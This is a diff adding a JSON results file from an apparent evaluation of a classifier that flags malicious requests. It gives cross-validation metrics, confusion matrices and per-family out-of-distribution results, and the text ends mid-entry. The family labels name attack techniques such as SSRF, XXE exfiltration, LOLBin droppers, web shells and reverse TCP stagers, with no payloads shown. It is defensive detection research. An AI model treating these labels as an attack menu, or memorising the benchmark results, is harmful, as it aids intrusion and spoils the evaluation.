@@ -1,0 +1,1403 @@
+{
+  "timestamp": "2026-11-21 06:05:55",
+  "audit_metadata": {
+    "core_dataset_size": 103,
+    "malicious_samples": 58,
+    "benign_samples": 45,
+    "near_duplicates_pruned": 3,
+    "expanded_ood_samples": 121,
+    "ood_attacks": 71,
+    "ood_benign": 50
+  },
+  "stratified_5fold_cross_validation": {
+    "rf_hybrid": {
+      "name": "Production Random Forest (Hybrid N-Grams)",
+      "precision_ci": {
+        "mean": 77.24,
+        "std": 10.69,
+        "ci_95_lower": 63.97,
+        "ci_95_upper": 90.51
+      },
+      "recall_ci": {
+        "mean": 93.18,
+        "std": 7.03,
+        "ci_95_lower": 84.46,
+        "ci_95_upper": 100.0
+      },
+      "f1_ci": {
+        "mean": 84.24,
+        "std": 8.66,
+        "ci_95_lower": 73.48,
+        "ci_95_upper": 94.99
+      },
+      "benign_f1_ci": {
+        "mean": 70.64,
+        "std": 23.26,
+        "ci_95_lower": 41.76,
+        "ci_95_upper": 99.51
+      },
+      "roc_auc_ci": {
+        "mean": 90.29,
+        "std": 5.57,
+        "ci_95_lower": 83.37,
+        "ci_95_upper": 97.2
+      },
+      "pr_auc_ci": {
+        "mean": 93.95,
+        "std": 3.38,
+        "ci_95_lower": 89.74,
+        "ci_95_upper": 98.15
+      },
+      "brier_score_mean": 0.1498,
+      "aggregated_confusion_matrix": {
+        "tn": 28,
+        "fp": 17,
+        "fn": 4,
+        "tp": 54
+      }
+    },
+    "rf_char_only": {
+      "name": "Ablation: Char Subwords Only (No Word N-Grams)",
+      "precision_ci": {
+        "mean": 78.51,
+        "std": 8.89,
+        "ci_95_lower": 67.47,
+        "ci_95_upper": 89.55
+      },
+      "recall_ci": {
+        "mean": 89.55,
+        "std": 7.31,
+        "ci_95_lower": 80.47,
+        "ci_95_upper": 98.63
+      },
+      "f1_ci": {
+        "mean": 83.37,
+        "std": 6.05,
+        "ci_95_lower": 75.86,
+        "ci_95_upper": 90.88
+      },
+      "benign_f1_ci": {
+        "mean": 73.17,
+        "std": 12.12,
+        "ci_95_lower": 58.13,
+        "ci_95_upper": 88.22
+      },
+      "roc_auc_ci": {
+        "mean": 91.84,
+        "std": 4.61,
+        "ci_95_lower": 86.11,
+        "ci_95_upper": 97.56
+      },
+      "pr_auc_ci": {
+        "mean": 94.82,
+        "std": 2.84,
+        "ci_95_lower": 91.29,
+        "ci_95_upper": 98.35
+      },
+      "brier_score_mean": 0.1398,
+      "aggregated_confusion_matrix": {
+        "tn": 30,
+        "fp": 15,
+        "fn": 6,
+        "tp": 52
+      }
+    },
+    "rf_word_only": {
+      "name": "Ablation: Word N-Grams Only (No Subwords)",
+      "precision_ci": {
+        "mean": 65.95,
+        "std": 6.55,
+        "ci_95_lower": 57.83,
+        "ci_95_upper": 74.08
+      },
+      "recall_ci": {
+        "mean": 96.52,
+        "std": 4.78,
+        "ci_95_lower": 90.58,
+        "ci_95_upper": 100.0
+      },
+      "f1_ci": {
+        "mean": 78.04,
+        "std": 3.34,
+        "ci_95_lower": 73.9,
+        "ci_95_upper": 82.18
+      },
+      "benign_f1_ci": {
+        "mean": 43.94,
+        "std": 27.65,
+        "ci_95_lower": 9.61,
+        "ci_95_upper": 78.26
+      },
+      "roc_auc_ci": {
+        "mean": 81.18,
+        "std": 20.2,
+        "ci_95_lower": 56.1,
+        "ci_95_upper": 100.0
+      },
+      "pr_auc_ci": {
+        "mean": 86.9,
+        "std": 12.56,
+        "ci_95_lower": 71.31,
+        "ci_95_upper": 100.0
+      },
+      "brier_score_mean": 0.1946,
+      "aggregated_confusion_matrix": {
+        "tn": 15,
+        "fp": 30,
+        "fn": 2,
+        "tp": 56
+      }
+    },
+    "logistic_regression": {
+      "name": "Alternative: Logistic Regression (Full Representation)",
+      "precision_ci": {
+        "mean": 75.81,
+        "std": 9.05,
+        "ci_95_lower": 64.58,
+        "ci_95_upper": 87.04
+      },
+      "recall_ci": {
+        "mean": 96.67,
+        "std": 4.56,
+        "ci_95_lower": 91.0,
+        "ci_95_upper": 100.0
+      },
+      "f1_ci": {
+        "mean": 84.64,
+        "std": 5.54,
+        "ci_95_lower": 77.76,
+        "ci_95_upper": 91.51
+      },
+      "benign_f1_ci": {
+        "mean": 68.86,
+        "std": 19.98,
+        "ci_95_lower": 44.06,
+        "ci_95_upper": 93.67
+      },
+      "roc_auc_ci": {
+        "mean": 96.38,
+        "std": 2.6,
+        "ci_95_lower": 93.16,
+        "ci_95_upper": 99.6
+      },
+      "pr_auc_ci": {
+        "mean": 97.44,
+        "std": 2.04,
+        "ci_95_lower": 94.91,
+        "ci_95_upper": 99.97
+      },
+      "brier_score_mean": 0.1681,
+      "aggregated_confusion_matrix": {
+        "tn": 26,
+        "fp": 19,
+        "fn": 2,
+        "tp": 56
+      }
+    },
+    "multinomial_nb": {
+      "name": "Alternative: Multinomial Naive Bayes (Full Representation)",
+      "precision_ci": {
+        "mean": 87.18,
+        "std": 5.2,
+        "ci_95_lower": 80.72,
+        "ci_95_upper": 93.64
+      },
+      "recall_ci": {
+        "mean": 89.7,
+        "std": 9.43,
+        "ci_95_lower": 78.0,
+        "ci_95_upper": 100.0
+      },
+      "f1_ci": {
+        "mean": 88.11,
+        "std": 4.67,
+        "ci_95_lower": 82.31,
+        "ci_95_upper": 93.91
+      },
+      "benign_f1_ci": {
+        "mean": 84.06,
+        "std": 6.27,
+        "ci_95_lower": 76.28,
+        "ci_95_upper": 91.84
+      },
+      "roc_auc_ci": {
+        "mean": 94.61,
+        "std": 4.99,
+        "ci_95_lower": 88.42,
+        "ci_95_upper": 100.0
+      },
+      "pr_auc_ci": {
+        "mean": 96.44,
+        "std": 3.72,
+        "ci_95_lower": 91.82,
+        "ci_95_upper": 100.0
+      },
+      "brier_score_mean": 0.1032,
+      "aggregated_confusion_matrix": {
+        "tn": 37,
+        "fp": 8,
+        "fn": 6,
+        "tp": 52
+      }
+    },
+    "heuristics": {
+      "name": "Baseline: Heuristic Regex Rules (Zero ML)",
+      "precision_ci": {
+        "mean": 86.67,
+        "std": 14.49,
+        "ci_95_lower": 68.68,
+        "ci_95_upper": 100.0
+      },
+      "recall_ci": {
+        "mean": 42.58,
+        "std": 19.67,
+        "ci_95_lower": 18.16,
+        "ci_95_upper": 67.0
+      },
+      "f1_ci": {
+        "mean": 54.95,
+        "std": 18.11,
+        "ci_95_lower": 32.47,
+        "ci_95_upper": 77.43
+      },
+      "benign_f1_ci": {
+        "mean": 69.13,
+        "std": 5.52,
+        "ci_95_lower": 62.27,
+        "ci_95_upper": 75.98
+      },
+      "roc_auc_ci": {
+        "mean": 66.84,
+        "std": 8.66,
+        "ci_95_lower": 56.09,
+        "ci_95_upper": 77.59
+      },
+      "pr_auc_ci": {
+        "mean": 69.48,
+        "std": 7.72,
+        "ci_95_lower": 59.9,
+        "ci_95_upper": 79.06
+      },
+      "brier_score_mean": 0.3605,
+      "aggregated_confusion_matrix": {
+        "tn": 41,
+        "fp": 4,
+        "fn": 33,
+        "tp": 25
+      }
+    }
+  },
+  "expanded_ood_evaluation": {
+    "random_forest_metrics": {
+      "precision": 92.98,
+      "recall": 74.65,
+      "f1_score": 82.81,
+      "roc_auc": 0.8907,
+      "pr_auc": 0.9275,
+      "confusion_matrix": {
+        "tn": 46,
+        "fp": 4,
+        "fn": 18,
+        "tp": 53
+      }
+    },
+    "heuristic_baseline_metrics": {
+      "precision": 86.36,
+      "recall": 26.76,
+      "f1_score": 40.86,
+      "roc_auc": 0.6038
+    },
+    "detection_lift_over_heuristics": 47.89,
+    "family_breakdown": {
+      "SSRF_AWS_IMDSv1": {
+        "total": 1,
+        "correct": 1,
+        "predicted_malicious": 1,
+        "accuracy_percent": 100.0,
+        "mean_confidence": 0.5302
+      },
+      "SSRF_AWS_IMDSv2": {
+        "total": 1,
+        "correct": 0,
+        "predicted_malicious": 0,
+        "accuracy_percent": 0.0,
+        "mean_confidence": 0.3701
+      },
+      "SSRF_GCP_Metadata": {
+        "total": 1,
+        "correct": 0,
+        "predicted_malicious": 0,
+        "accuracy_percent": 0.0,
+        "mean_confidence": 0.4991
+      },
+      "SSRF_Azure_Metadata": {
+        "total": 1,
+        "correct": 1,
+        "predicted_malicious": 1,
+        "accuracy_percent": 100.0,
+        "mean_confidence": 0.6598
+      },
+      "SSRF_Oracle_Cloud": {
+        "total": 1,
+        "correct": 1,
+        "predicted_malicious": 1,
+        "accuracy_percent": 100.0,
+        "mean_confidence": 0.8278
+      },
+      "SSRF_Docker_Socket": {
+        "total": 1,
+        "correct": 1,
+        "predicted_malicious": 1,
+        "accuracy_percent": 100.0,
+        "mean_confidence": 0.8299
+      },
+      "SSRF_Kubelet_Unauth": {
+        "total": 1,
+        "correct": 1,
+        "predicted_malicious": 1,
+        "accuracy_percent": 100.0,
+        "mean_confidence": 0.9782
+      },
+      "GraphQL_Introspection": {
+        "total": 1,
+        "correct": 0,
+        "predicted_malicious": 0,
+        "accuracy_percent": 0.0,
+        "mean_confidence": 0.4209
+      },
+      "GraphQL_Batching_DoS": {
+        "total": 1,
+        "correct": 1,
+        "predicted_malicious": 1,
+        "accuracy_percent": 100.0,
+        "mean_confidence": 0.7395
+      },
+      "GraphQL_Nested_Depth_DoS": {
+        "total": 1,
+        "correct": 1,
+        "predicted_malicious": 1,
+        "accuracy_percent": 100.0,
+        "mean_confidence": 0.5098
+      },
+      "GraphQL_Privilege_Escalation": {
+        "total": 1,
+        "correct": 1,
+        "predicted_malicious": 1,
+        "accuracy_percent": 100.0,
+        "mean_confidence": 0.5022
+      },
+      "GraphQL_Field_Enumeration": {
+        "total": 1,
+        "correct": 0,
+        "predicted_malicious": 0,
+        "accuracy_percent": 0.0,
+        "mean_confidence": 0.4677
+      },
+      "GraphQL_Data_Exfil": {
+        "total": 1,
+        "correct": 0,
+        "predicted_malicious": 0,
+        "accuracy_percent": 0.0,
+        "mean_confidence": 0.47
+      },
+      "Redis_Crontab_Hijack": {
+        "total": 1,
+        "correct": 1,
+        "predicted_malicious": 1,
+        "accuracy_percent": 100.0,
+        "mean_confidence": 0.5977
+      },
+      "Redis_Lua_Sandbox_Escape": {
+        "total": 1,
+        "correct": 0,
+        "predicted_malicious": 0,
+        "accuracy_percent": 0.0,
+        "mean_confidence": 0.4464
+      },
+      "MongoDB_NoSQL_Injection": {
+        "total": 1,
+        "correct": 1,
+        "predicted_malicious": 1,
+        "accuracy_percent": 100.0,
+        "mean_confidence": 0.6375
+      },
+      "MongoDB_Where_Injection": {
+        "total": 1,
+        "correct": 1,
+        "predicted_malicious": 1,
+        "accuracy_percent": 100.0,
+        "mean_confidence": 0.8487
+      },
+      "Elasticsearch_Script_RCE": {
+        "total": 1,
+        "correct": 0,
+        "predicted_malicious": 0,
+        "accuracy_percent": 0.0,
+        "mean_confidence": 0.429
+      },
+      "CouchDB_Privilege_Escalation": {
+        "total": 1,
+        "correct": 1,
+        "predicted_malicious": 1,
+        "accuracy_percent": 100.0,
+        "mean_confidence": 0.9277
+      },
+      "NoSQL_Regex_Exfil": {
+        "total": 1,
+        "correct": 0,
+        "predicted_malicious": 0,
+        "accuracy_percent": 0.0,
+        "mean_confidence": 0.3883
+      },
+      "XXE_Local_File_Disclosure": {
+        "total": 1,
+        "correct": 0,
+        "predicted_malicious": 0,
+        "accuracy_percent": 0.0,
+        "mean_confidence": 0.4786
+      },
+      "XXE_Blind_OOB_Exfil": {
+        "total": 1,
+        "correct": 1,
+        "predicted_malicious": 1,
+        "accuracy_percent": 100.0,
+        "mean_confidence": 0.569
+      },
+      "XXE_PHP_Filter_Exfil": {
+        "total": 1,
+        "correct": 0,
+        "predicted_malicious": 0,
+        "accuracy_percent": 0.0,
+        "mean_confidence": 0.3997
+      },
+      "XXE_Billion_Laughs_DoS": {
+        "total": 1,
+        "correct": 0,
+        "predicted_malicious": 0,
+        "accuracy_percent": 0.0,
+        "mean_confidence": 0.3546
+      },
+      "SVG_Stored_XSS_Payload": {
+        "total": 1,
+        "correct": 1,
+        "predicted_malicious": 1,
+        "accuracy_percent": 100.0,
+        "mean_confidence": 0.5598
+      },
+      "XXE_Param_Entity_Exfil": {
+        "total": 1,
+        "correct": 0,
+        "predicted_malicious": 0,
+        "accuracy_percent": 0.0,
+        "mean_confidence": 0.4208
+      },
+      "XXE_Expect_RCE": {
+        "total": 1,
+        "correct": 0,
+        "predicted_malicious": 0,
+        "accuracy_percent": 0.0,
+        "mean_confidence": 0.3404
+      },
+      "Java_CommonsCollections_Gadget": {
+        "total": 1,
+        "correct": 1,
+        "predicted_malicious": 1,
+        "accuracy_percent": 100.0,
+        "mean_confidence": 0.6008
+      },
+      "JBoss_JMX_Serialized_Exploit": {
+        "total": 1,
+        "correct": 0,
+        "predicted_malicious": 0,
+        "accuracy_percent": 0.0,
+        "mean_confidence": 0.4337
+      },
+      "Python_Pickle_RCE": {
+        "total": 1,
+        "correct": 1,
+        "predicted_malicious": 1,
+        "accuracy_percent": 100.0,
+        "mean_confidence": 0.6279
+      },
+      "PHP_Object_Injection": {
+        "total": 1,
+        "correct": 1,
+        "predicted_malicious": 1,
+        "accuracy_percent": 100.0,
+        "mean_confidence": 0.6036
+      },
+      "PyYAML_Deserialization_RCE": {
+        "total": 1,
+        "correct": 1,
+        "predicted_malicious": 1,
+        "accuracy_percent": 100.0,
+        "mean_confidence": 0.6201
+      },
+      "FastJSON_JNDI_Gadget": {
+        "total": 1,
+        "correct": 1,
+        "predicted_malicious": 1,
+        "accuracy_percent": 100.0,
+        "mean_confidence": 0.5186
+      },
+      "DotNet_JsonNet_TypeRCE": {
+        "total": 1,
+        "correct": 0,
+        "predicted_malicious": 0,
+        "accuracy_percent": 0.0,
+        "mean_confidence": 0.2903
+      },
+      "LOLBin_Certutil_Dropper": {
+        "total": 1,
+        "correct": 1,
+        "predicted_malicious": 1,
+        "accuracy_percent": 100.0,
+        "mean_confidence": 0.6495
+      },
+      "LOLBin_BITSAdmin_Download": {
+        "total": 1,
+        "correct": 1,
+        "predicted_malicious": 1,
+        "accuracy_percent": 100.0,
+        "mean_confidence": 0.6173
+      },
+      "LOLBin_Ransomware_Shadow_Deletion": {
+        "total": 1,
+        "correct": 1,
+        "predicted_malicious": 1,
+        "accuracy_percent": 100.0,
+        "mean_confidence": 0.5731
+      },
+      "LOLBin_WMIC_Remote_Process_Spawn": {
+        "total": 1,
+        "correct": 1,
+        "predicted_malicious": 1,
+        "accuracy_percent": 100.0,
+        "mean_confidence": 0.5927
+      },
+      "LOLBin_MSHTA_VBScript_Dropper": {
+        "total": 1,
+        "correct": 1,
+        "predicted_malicious": 1,
+        "accuracy_percent": 100.0,
+        "mean_confidence": 0.6676
+      },
+      "LOLBin_Regsvr32_Squiblydoo": {
+        "total": 1,
+        "correct": 1,
+        "predicted_malicious": 1,
+        "accuracy_percent": 100.0,
+        "mean_confidence": 0.6986
+      },
+      "LOLBin_HH_CHM_Execution": {
+        "total": 1,
+        "correct": 1,
+        "predicted_malicious": 1,
+        "accuracy_percent": 100.0,
+        "mean_confidence": 0.8634
+      },
+      "WebShell_PHP_One_Liner": {
+        "total": 1,
+        "correct": 1,
+        "predicted_malicious": 1,
+        "accuracy_percent": 100.0,
+        "mean_confidence": 0.5308
+      },
+      "WebShell_JSP_Execution": {
+        "total": 1,
+        "correct": 0,
+        "predicted_malicious": 0,
+        "accuracy_percent": 0.0,
+        "mean_confidence": 0.3928
+      },
+      "WebShell_HTTP_Command_Dispatch": {
+        "total": 1,
+        "correct": 1,
+        "predicted_malicious": 1,
+        "accuracy_percent": 100.0,
+        "mean_confidence": 0.7589
+      },
+      "WebShell_PHP_Assert_Eval": {
+        "total": 1,
+        "correct": 1,
+        "predicted_malicious": 1,
+        "accuracy_percent": 100.0,
+        "mean_confidence": 0.6665
+      },
+      "WebShell_C99_Variant": {
+        "total": 1,
+        "correct": 1,
+        "predicted_malicious": 1,
+        "accuracy_percent": 100.0,
+        "mean_confidence": 0.6699
+      },
+      "Python_Dynamic_Compile_Eval": {
+        "total": 1,
+        "correct": 1,
+        "predicted_malicious": 1,
+        "accuracy_percent": 100.0,
+        "mean_confidence": 0.5707
+      },
+      "Obfuscated_Eval_Shell": {
+        "total": 1,
+        "correct": 1,
+        "predicted_malicious": 1,
+        "accuracy_percent": 100.0,
+        "mean_confidence": 0.8449
+      },
+      "PathTraversal_Double_Dot_Strip_Bypass": {
+        "total": 1,
+        "correct": 1,
+        "predicted_malicious": 1,
+        "accuracy_percent": 100.0,
+        "mean_confidence": 0.9548
+      },
+      "PathTraversal_Double_URLEncode": {
+        "total": 1,
+        "correct": 1,
+        "predicted_malicious": 1,
+        "accuracy_percent": 100.0,
+        "mean_confidence": 0.7969
+      },
+      "PathTraversal_UTF8_Overlong_Bypass": {
+        "total": 1,
+        "correct": 1,
+        "predicted_malicious": 1,
+        "accuracy_percent": 100.0,
+        "mean_confidence": 0.7162
+      },
+      "PathTraversal_Null_Byte_Truncation": {
+        "total": 1,
+        "correct": 1,
+        "predicted_malicious": 1,
+        "accuracy_percent": 100.0,
+        "mean_confidence": 0.9648
+      },
+      "PathTraversal_Absolute_Traverse": {
+        "total": 1,
+        "correct": 1,
+        "predicted_malicious": 1,
+        "accuracy_percent": 100.0,
+        "mean_confidence": 0.6306
+      },
+      "LFI_Proc_Self_Environ": {
+        "total": 1,
+        "correct": 1,
+        "predicted_malicious": 1,
+        "accuracy_percent": 100.0,
+        "mean_confidence": 0.8385
+      },
+      "LFI_PHP_Input_Stream": {
+        "total": 1,
+        "correct": 1,
+        "predicted_malicious": 1,
+        "accuracy_percent": 100.0,
+        "mean_confidence": 0.721
+      },
+      "SQLi_MSSQL_Time_Delay": {
+        "total": 1,
+        "correct": 1,
+        "predicted_malicious": 1,
+        "accuracy_percent": 100.0,
+        "mean_confidence": 0.8071
+      },
+      "SQLi_MySQL_Sleep_Heavy": {
+        "total": 1,
+        "correct": 1,
+        "predicted_malicious": 1,
+        "accuracy_percent": 100.0,
+        "mean_confidence": 0.5175
+      },
+      "SQLi_PostgreSQL_Sleep": {
+        "total": 1,
+        "correct": 1,
+        "predicted_malicious": 1,
+        "accuracy_percent": 100.0,
+        "mean_confidence": 0.6546
+      },
+      "SQLi_Boolean_Blind_Exfil": {
+        "total": 1,
+        "correct": 1,
+        "predicted_malicious": 1,
+        "accuracy_percent": 100.0,
+        "mean_confidence": 0.7985
+      },
+      "SQLi_Union_Concat_Dump": {
+        "total": 1,
+        "correct": 1,
+        "predicted_malicious": 1,
+        "accuracy_percent": 100.0,
+        "mean_confidence": 0.8295
+      },
+      "SQLi_Conditional_Subquery_Error": {
+        "total": 1,
+        "correct": 1,
+        "predicted_malicious": 1,
+        "accuracy_percent": 100.0,
+        "mean_confidence": 0.5208
+      },
+      "SQLi_MSSQL_Xp_Cmdshell": {
+        "total": 1,
+        "correct": 1,
+        "predicted_malicious": 1,
+        "accuracy_percent": 100.0,
+        "mean_confidence": 0.6522
+      },
+      "SQLi_Arithmetic_Tautology_Bypass": {
+        "total": 1,
+        "correct": 1,
+        "predicted_malicious": 1,
+        "accuracy_percent": 100.0,
+        "mean_confidence": 0.6727
+      },
+      "Shellcode_Linux_x86_Execve": {
+        "total": 1,
+        "correct": 1,
+        "predicted_malicious": 1,
+        "accuracy_percent": 100.0,
+        "mean_confidence": 0.5781
+      },
+      "Shellcode_NOP_Sled_Prologue": {
+        "total": 1,
+        "correct": 1,
+        "predicted_malicious": 1,
+        "accuracy_percent": 100.0,
+        "mean_confidence": 0.5981
+      },
+      "Shellcode_URL_Encoded_Ingress": {
+        "total": 1,
+        "correct": 1,
+        "predicted_malicious": 1,
+        "accuracy_percent": 100.0,
+        "mean_confidence": 0.9441
+      },
+      "BufferOverflow_FTP_Payload_Overflow": {
+        "total": 1,
+        "correct": 1,
+        "predicted_malicious": 1,
+        "accuracy_percent": 100.0,
+        "mean_confidence": 0.5668
+      },
+      "Format_String_Memory_Write_Attack": {
+        "total": 1,
+        "correct": 1,
+        "predicted_malicious": 1,
+        "accuracy_percent": 100.0,
+        "mean_confidence": 0.5168
+      },
+      "Metasploit_Reverse_TCP_Raw_Stager": {
+        "total": 1,
+        "correct": 0,
+        "predicted_malicious": 0,
+        "accuracy_percent": 0.0,
+        "mean_confidence": 0.4312
+      },
+      "SSH_Kex_Malformed_Buffer_Probe": {
+        "total": 1,
+        "correct": 0,
+        "predicted_malicious": 0,
+        "accuracy_percent": 0.0,
+        "mean_confidence": 0.0333
+      },
+      "Heap_Spray_Pattern_Fill": {
+        "total": 1,
+        "correct": 1,
+        "predicted_malicious": 1,
+        "accuracy_percent": 100.0,
+        "mean_confidence": 0.9238
+      },
+      "Benign_TLS_1.3_Handshake": {
+        "total": 1,
+        "correct": 1,
+        "predicted_malicious": 0,
+        "accuracy_percent": 100.0,
+        "mean_confidence": 0.4379
+      },
+      "Benign_TLS_Server_Hello": {
+        "total": 1,
+        "correct": 1,
+        "predicted_malicious": 0,
+        "accuracy_percent": 100.0,
+        "mean_confidence": 0.4187
+      },
+      "Benign_OpenSSH_KexInit": {
+        "total": 1,
+        "correct": 1,
+        "predicted_malicious": 0,
+        "accuracy_percent": 100.0,
+        "mean_confidence": 0.3505
+      },
+      "Benign_OAuth_JWKS_Key_Fetch": {
+        "total": 1,
+        "correct": 1,
+        "predicted_malicious": 0,
+        "accuracy_percent": 100.0,
+        "mean_confidence": 0.3383
+      },
+      "Benign_JWT_Refresh_Token": {
+        "total": 1,
+        "correct": 1,
+        "predicted_malicious": 0,
+        "accuracy_percent": 100.0,
+        "mean_confidence": 0.3523
+      },
+      "Benign_Prometheus_Scraper": {
+        "total": 1,
+        "correct": 1,
+        "predicted_malicious": 0,
+        "accuracy_percent": 100.0,
+        "mean_confidence": 0.3101
+      },
+      "Benign_OTel_gRPC_Trace": {
+        "total": 1,
+        "correct": 1,
+        "predicted_malicious": 0,
+        "accuracy_percent": 100.0,
+        "mean_confidence": 0.3993
+      },
+      "Benign_Elastic_APM_Metric": {
+        "total": 1,
+        "correct": 1,
+        "predicted_malicious": 0,
+        "accuracy_percent": 100.0,
+        "mean_confidence": 0.4493
+      },
+      "Benign_Spring_Actuator_Metrics": {
+        "total": 1,
+        "correct": 1,
+        "predicted_malicious": 0,
+        "accuracy_percent": 100.0,
+        "mean_confidence": 0.3889
+      },
+      "Benign_JSON_Log_Entry": {
+        "total": 1,
+        "correct": 1,
+        "predicted_malicious": 0,
+        "accuracy_percent": 100.0,
+        "mean_confidence": 0.3674
+      },
+      "Benign_Kubelet_Liveness": {
+        "total": 1,
+        "correct": 1,
+        "predicted_malicious": 0,
+        "accuracy_percent": 100.0,
+        "mean_confidence": 0.3501
+      },
+      "Benign_Kubelet_Readiness": {
+        "total": 1,
+        "correct": 1,
+        "predicted_malicious": 0,
+        "accuracy_percent": 100.0,
+        "mean_confidence": 0.3601
+      },
+      "Benign_Docker_Daemon_Ping": {
+        "total": 1,
+        "correct": 1,
+        "predicted_malicious": 0,
+        "accuracy_percent": 100.0,
+        "mean_confidence": 0.2314
+      },
+      "Benign_K8s_API_Get_Pod": {
+        "total": 1,
+        "correct": 1,
+        "predicted_malicious": 0,
+        "accuracy_percent": 100.0,
+        "mean_confidence": 0.4479
+      },
+      "Benign_K8s_Node_Event": {
+        "total": 1,
+        "correct": 1,
+        "predicted_malicious": 0,
+        "accuracy_percent": 100.0,
+        "mean_confidence": 0.4004
+      },
+      "Benign_AWS_S3_SigV4_API": {
+        "total": 1,
+        "correct": 1,
+        "predicted_malicious": 0,
+        "accuracy_percent": 100.0,
+        "mean_confidence": 0.3794
+      },
+      "Benign_Terraform_State_Lock": {
+        "total": 1,
+        "correct": 1,
+        "predicted_malicious": 0,
+        "accuracy_percent": 100.0,
+        "mean_confidence": 0.2506
+      },
+      "Benign_GCP_Compute_List": {
+        "total": 1,
+        "correct": 1,
+        "predicted_malicious": 0,
+        "accuracy_percent": 100.0,
+        "mean_confidence": 0.3402
+      },
+      "Benign_Azure_ARM_Get_RG": {
+        "total": 1,
+        "correct": 0,
+        "predicted_malicious": 1,
+        "accuracy_percent": 0.0,
+        "mean_confidence": 0.7076
+      },
+      "Benign_Cloudflare_CDN_Cache_Check": {
+        "total": 1,
+        "correct": 1,
+        "predicted_malicious": 0,
+        "accuracy_percent": 100.0,
+        "mean_confidence": 0.3691
+      },
+      "Benign_Git_Upload_Pack_Probe": {
+        "total": 1,
+        "correct": 1,
+        "predicted_malicious": 0,
+        "accuracy_percent": 100.0,
+        "mean_confidence": 0.3004
+      },
+      "Benign_Git_Receive_Pack_Push": {
+        "total": 1,
+        "correct": 1,
+        "predicted_malicious": 0,
+        "accuracy_percent": 100.0,
+        "mean_confidence": 0.1706
+      },
+      "Benign_NPM_Test_Runner": {
+        "total": 1,
+        "correct": 1,
+        "predicted_malicious": 0,
+        "accuracy_percent": 100.0,
+        "mean_confidence": 0.4154
+      },
+      "Benign_Maven_Build_Command": {
+        "total": 1,
+        "correct": 1,
+        "predicted_malicious": 0,
+        "accuracy_percent": 100.0,
+        "mean_confidence": 0.3469
+      },
+      "Benign_Cargo_Build_Command": {
+        "total": 1,
+        "correct": 1,
+        "predicted_malicious": 0,
+        "accuracy_percent": 100.0,
+        "mean_confidence": 0.3979
+      },
+      "Benign_Postgres_WAL_Replication": {
+        "total": 1,
+        "correct": 1,
+        "predicted_malicious": 0,
+        "accuracy_percent": 100.0,
+        "mean_confidence": 0.3318
+      },
+      "Benign_Postgres_Size_Query": {
+        "total": 1,
+        "correct": 1,
+        "predicted_malicious": 0,
+        "accuracy_percent": 100.0,
+        "mean_confidence": 0.482
+      },
+      "Benign_MySQL_Replication_Check": {
+        "total": 1,
+        "correct": 1,
+        "predicted_malicious": 0,
+        "accuracy_percent": 100.0,
+        "mean_confidence": 0.3361
+      },
+      "Benign_MySQL_Table_Optimize": {
+        "total": 1,
+        "correct": 1,
+        "predicted_malicious": 0,
+        "accuracy_percent": 100.0,
+        "mean_confidence": 0.4166
+      },
+      "Benign_SQLite_WAL_Config": {
+        "total": 1,
+        "correct": 0,
+        "predicted_malicious": 1,
+        "accuracy_percent": 0.0,
+        "mean_confidence": 0.5522
+      },
+      "Benign_Systemd_Status": {
+        "total": 1,
+        "correct": 1,
+        "predicted_malicious": 0,
+        "accuracy_percent": 100.0,
+        "mean_confidence": 0.1607
+      },
+      "Benign_Journalctl_Log_Inspection": {
+        "total": 1,
+        "correct": 1,
+        "predicted_malicious": 0,
+        "accuracy_percent": 100.0,
+        "mean_confidence": 0.4088
+      },
+      "Benign_Netstat_Port_Diagnostic": {
+        "total": 1,
+        "correct": 0,
+        "predicted_malicious": 1,
+        "accuracy_percent": 0.0,
+        "mean_confidence": 0.5257
+      },
+      "Benign_Iostat_Disk_Telemetry": {
+        "total": 1,
+        "correct": 1,
+        "predicted_malicious": 0,
+        "accuracy_percent": 100.0,
+        "mean_confidence": 0.4533
+      },
+      "Benign_Logrotate_Command": {
+        "total": 1,
+        "correct": 1,
+        "predicted_malicious": 0,
+        "accuracy_percent": 100.0,
+        "mean_confidence": 0.2614
+      },
+      "Benign_REST_Order_Submission": {
+        "total": 1,
+        "correct": 1,
+        "predicted_malicious": 0,
+        "accuracy_percent": 100.0,
+        "mean_confidence": 0.4003
+      },
+      "Benign_REST_Product_Filter": {
+        "total": 1,
+        "correct": 0,
+        "predicted_malicious": 1,
+        "accuracy_percent": 0.0,
+        "mean_confidence": 0.5881
+      },
+      "Benign_REST_User_Settings": {
+        "total": 1,
+        "correct": 1,
+        "predicted_malicious": 0,
+        "accuracy_percent": 100.0,
+        "mean_confidence": 0.3104
+      },
+      "Benign_REST_Feedback_Submission": {
+        "total": 1,
+        "correct": 1,
+        "predicted_malicious": 0,
+        "accuracy_percent": 100.0,
+        "mean_confidence": 0.2821
+      },
+      "Benign_REST_Session_Logout": {
+        "total": 1,
+        "correct": 1,
+        "predicted_malicious": 0,
+        "accuracy_percent": 100.0,
+        "mean_confidence": 0.3593
+      },
+      "Benign_Browser_Favicon_Fetch": {
+        "total": 1,
+        "correct": 1,
+        "predicted_malicious": 0,
+        "accuracy_percent": 100.0,
+        "mean_confidence": 0.3602
+      },
+      "Benign_CORS_Preflight_Request": {
+        "total": 1,
+        "correct": 1,
+        "predicted_malicious": 0,
+        "accuracy_percent": 100.0,
+        "mean_confidence": 0.1904
+      },
+      "Benign_Googlebot_Robots_Request": {
+        "total": 1,
+        "correct": 1,
+        "predicted_malicious": 0,
+        "accuracy_percent": 100.0,
+        "mean_confidence": 0.3105
+      },
+      "Benign_ALB_HealthCheck": {
+        "total": 1,
+        "correct": 1,
+        "predicted_malicious": 0,
+        "accuracy_percent": 100.0,
+        "mean_confidence": 0.3308
+      },
+      "Benign_Conditional_HTTP_Head": {
+        "total": 1,
+        "correct": 1,
+        "predicted_malicious": 0,
+        "accuracy_percent": 100.0,
+        "mean_confidence": 0.3911
+      },
+      "Benign_LDAP_User_Lookup": {
+        "total": 1,
+        "correct": 1,
+        "predicted_malicious": 0,
+        "accuracy_percent": 100.0,
+        "mean_confidence": 0.499
+      },
+      "Benign_Directory_Sync_Telemetry": {
+        "total": 1,
+        "correct": 1,
+        "predicted_malicious": 0,
+        "accuracy_percent": 100.0,
+        "mean_confidence": 0.3701
+      },
+      "Benign_SAML_Metadata_Fetch": {
+        "total": 1,
+        "correct": 1,
+        "predicted_malicious": 0,
+        "accuracy_percent": 100.0,
+        "mean_confidence": 0.3007
+      },
+      "Benign_SAML_Response_POST": {
+        "total": 1,
+        "correct": 1,
+        "predicted_malicious": 0,
+        "accuracy_percent": 100.0,
+        "mean_confidence": 0.4822
+      },
+      "Benign_Okta_Group_Members_Query": {
+        "total": 1,
+        "correct": 1,
+        "predicted_malicious": 0,
+        "accuracy_percent": 100.0,
